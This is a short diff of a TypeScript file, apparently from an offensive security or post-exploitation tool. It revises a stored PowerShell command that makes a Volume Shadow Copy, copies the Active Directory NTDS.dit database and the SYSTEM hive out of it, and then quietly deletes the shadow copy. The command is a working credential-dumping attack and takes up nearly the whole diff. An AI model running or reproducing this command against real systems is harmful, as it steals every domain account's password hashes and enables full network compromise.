@@ -578,7 +578,7 @@ export const NTDS_REGPATH_CMD =
   "(Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NTDS\\Parameters' -Name 'DSA Database file' -ErrorAction Stop).'DSA Database file'";
 
 export const DEFAULT_NTDS_DUMP_CMD =
-  "$vol='{NTDS_PATH}'.Substring(0,2);$rel='{NTDS_PATH}'.Substring(2);$s=(vssadmin create shadow /for=$vol 2>&1|Out-String);$d=($s|Select-String 'Volume Name: (.+)').Matches[0].Groups[1].Value.Trim();copy \"$d$rel\" '{NTDS}';copy \"$d\\Windows\\System32\\config\\SYSTEM\" '{SYSTEM}';$id=($s|Select-String 'Copy ID: (\\{[^}]+\\})').Matches[0].Groups[1].Value;vssadmin delete shadows /shadow=$id /quiet";
+  "$ErrorActionPreference='Stop';$vol='{NTDS_PATH}'.Substring(0,2);$rel='{NTDS_PATH}'.Substring(2);$s=(vssadmin create shadow /for=$vol 2>&1|Out-String);if($s -notmatch 'successfully created'){throw \"VSS shadow creation failed: $s\"};$m=($s|Select-String 'Volume Name:\\s*(.+)');if(!$m){throw \"Could not parse shadow volume from VSS output\"};$d=$m.Matches[0].Groups[1].Value.Trim();[IO.File]::Copy(\"$d$rel\",'{NTDS}',$true);[IO.File]::Copy(\"$d\\Windows\\System32\\config\\SYSTEM\",'{SYSTEM}',$true);try{$sid=($s|Select-String 'Shadow Copy ID:\\s*(\\{[^}]+\\})');if($sid){vssadmin delete shadows /shadow=$($sid.Matches[0].Groups[1].Value) /quiet 2>&1|Out-Null}}catch{};'OK'";
 
 export function generateNtdsTempPaths(tempDir = "C:\\Windows\\Temp"): { ntds: string; system: string } {
   const hex = Array.from({ length: 8 }, () =>
